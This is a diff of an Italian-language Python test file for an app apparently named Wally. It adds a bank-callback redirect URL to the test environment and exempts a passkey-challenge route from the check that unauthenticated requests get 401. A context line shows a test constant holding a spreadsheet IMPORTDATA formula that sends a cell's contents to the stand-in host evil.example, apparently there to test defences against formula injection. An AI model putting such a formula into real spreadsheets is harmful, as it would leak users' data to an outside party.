@@ -24,7 +24,8 @@ FORMULA = '=IMPORTDATA("https://evil.example/?x="&A1)'
 @pytest.fixture(autouse=True)
 def ambiente(monkeypatch):
     for nome, valore in {"CRON_SECRET": "cron-di-prova", "WALLY_EMAIL_PROPRIETARI": "io@example.com, Lei@example.com",
-                         "VITE_GOOGLE_OAUTH_CLIENT_ID": "client-wally"}.items():
+                         "VITE_GOOGLE_OAUTH_CLIENT_ID": "client-wally",
+                         "EB_REDIRECT_URL": "https://wally.example/api/banca/callback"}.items():
         monkeypatch.setenv(nome, valore)
 
 
@@ -42,6 +43,8 @@ def test_ogni_rotta_senza_token_risponde_401(monkeypatch):
     for percorso, metodi in app.openapi()["paths"].items():
         if percorso == "/api/banca/callback":
             continue  # ci arriva la banca: è protetta dallo state firmato (test_accesso.py)
+        if percorso == "/api/passkey/entra/sfida":
+            continue  # dà solo un numero casuale a chi deve ancora entrare (test_passkey.py)
         for metodo in metodi:
             res = client.request(metodo.upper(), percorso, params={"foglio": "f"},
                                  json=None if metodo == "get" else corpo)
